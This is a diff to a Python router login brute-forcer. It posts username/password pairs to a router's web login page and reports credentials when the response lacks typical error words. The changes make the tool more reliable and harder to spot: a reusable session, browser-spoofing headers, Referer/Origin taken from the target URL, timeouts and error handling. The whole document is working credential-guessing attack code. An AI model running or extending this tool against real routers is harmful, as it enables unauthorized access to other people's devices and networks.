@@ -1,5 +1,6 @@
 import requests
 import sys
+from urllib.parse import urlparse
 
 print("""__        _______ ____
 \ \      / /  ___/ ___| YOUR
@@ -16,45 +17,63 @@ if usage.lower() == "y":
 else:
     pass
 
-url = input("Router's ip (default: http://192.168.1.1): ") # Be sure about the router ip
+url = input("Router's ip (default: http://192.168.1.1): ")  # Be sure about the router ip
 
 if not url:
     url = 'http://192.168.1.1'
 
-expression = {b"failed", b"error", b"incorrect", b"failure", b"try", b"again", b"invalid", b"upgrade", b"outdated", b"browser"} #you can add your own login page errors messages here
+# Parse URL to get base for Referer/Origin
+parsed_url = urlparse(url)
+base_url = f"{parsed_url.scheme}://{parsed_url.netloc}/"
+
+expression = {"failed", "error", "incorrect", "failure", "try", "again", "invalid", "upgrade", "outdated", "browser", "denied", "unauthorized"}
+
+# Create a session for connection reuse
+session = requests.Session()
+session.headers.update({
+    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8',
+    'Accept-Language': 'en-US,en;q=0.9',
+    'Connection': 'keep-alive',
+    'Upgrade-Insecure-Requests': '1',
+    'DNT': '1',
+})
 
 def brute(username, password, combinations_tested, total_combinations):
     data = {'username': username, 'password': password}
+    # Dynamic Referer/Origin based on target URL
     headers = {
-        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.0.0 Safari/537.36',
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9',
-        'Accept-Encoding': 'gzip, deflate, br',
-        'Accept-Language': 'en-US,en;q=0.9',
-        'Connection': 'keep-alive',
-        'Cache-Control': 'max-age=0',
-        'Upgrade-Insecure-Requests': '1',
-        'DNT': '1',
-        'Referer': 'http://192.168.1.1/',
-        'Origin': 'http://192.168.1.1/',
+        'Referer': base_url,
+        'Origin': base_url,
     }
     try:
-        a = requests.post(url, data=data, headers=headers, verify=False)
-        r_content = a.content.lower()
+        # Add timeout to prevent hanging
+        response = session.post(url, data=data, headers=headers, verify=False, timeout=10)
+        r_content = response.text.lower()
     except requests.exceptions.SSLError as e:
         print("SSL error:", e)
         sys.exit(1)
+    except requests.exceptions.Timeout:
+        print(f"\n[!] Request timeout for {username}:{password}")
+        return combinations_tested
+    except requests.exceptions.RequestException as e:
+        print(f"\n[!] Request error: {e}")
+        return combinations_tested
+
     combinations_tested += 1
     sys.stdout.write("\rCombinations tested: {}/{}".format(combinations_tested, total_combinations))
     sys.stdout.flush()
-    if b"upgrade" in r_content or b"outdated" in r_content or b"browser" in r_content:
-        print("\nError:", r_content)
+
+    if "upgrade" in r_content or "outdated" in r_content or "browser" in r_content:
+        print("\nError: Page requires browser/upgrade")
         print("\rIt's recommended to use wfs-browser-input.py")
         sys.exit()
+
     if not any(item in r_content for item in expression):
         print("\nBrute Forcing...")
         print("[+] Username: ", username)
         print("[+] Password: ", password)
-        print("Server Response:", r_content)
+        print("Server Response:", response.text[:500])
         sys.exit()
     return combinations_tested
 
@@ -87,6 +106,8 @@ def main():
                 combinations_tested = brute(username, password, combinations_tested, total_combinations)
     except KeyboardInterrupt:
         print("\n\033[91mExiting...\033[0m")
+    finally:
+        session.close()
 
 if __name__ == '__main__':
     requests.packages.urllib3.disable_warnings()
